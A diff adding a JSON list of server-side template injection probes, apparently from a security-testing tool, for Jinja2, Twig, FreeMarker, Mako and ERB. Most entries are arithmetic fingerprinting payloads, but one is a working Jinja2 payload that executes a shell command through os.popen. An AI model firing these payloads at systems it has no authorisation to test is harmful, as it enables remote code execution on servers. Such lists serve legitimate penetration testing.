@@ -1,0 +1,82 @@
+[
+  {
+    "bug_class": "ssti",
+    "context": "server template string",
+    "tech": "jinja2",
+    "waf": "none",
+    "payload": "{{7*7}}",
+    "encoding": "none",
+    "expected_signal": "49 rendered in response",
+    "verify": "baseline vs payload; search body for 49"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "server template string",
+    "tech": "jinja2",
+    "waf": "none",
+    "payload": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+    "encoding": "none",
+    "expected_signal": "command output in response",
+    "verify": "confirm benign 7*7 first, then bounded command"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "server template string",
+    "tech": "twig",
+    "waf": "none",
+    "payload": "{{7*'7'}}",
+    "encoding": "none",
+    "expected_signal": "49 or 7777777 rendered",
+    "verify": "fingerprint engine before deeper payloads"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "server template string",
+    "tech": "freemarker",
+    "waf": "none",
+    "payload": "${7*7}",
+    "encoding": "none",
+    "expected_signal": "49 rendered in response",
+    "verify": "baseline diff"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "server template string",
+    "tech": "mako",
+    "waf": "none",
+    "payload": "${7*7}",
+    "encoding": "none",
+    "expected_signal": "49 rendered in response",
+    "verify": "baseline diff; confirm engine via error message"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "server template string",
+    "tech": "erb",
+    "waf": "none",
+    "payload": "<%= 7*7 %>",
+    "encoding": "none",
+    "expected_signal": "49 rendered in response",
+    "verify": "baseline diff"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "server template string",
+    "tech": "jinja2",
+    "waf": "cloudflare",
+    "payload": "{{7*7}}",
+    "encoding": "url",
+    "expected_signal": "49 rendered",
+    "verify": "browser check if WAF challenges"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "error-based",
+    "tech": "template",
+    "waf": "none",
+    "payload": "{{7*7}}{{'7'*7}}",
+    "encoding": "none",
+    "expected_signal": "49 and 7777777 both rendered",
+    "verify": "paired probes confirm template evaluation"
+  }
+]
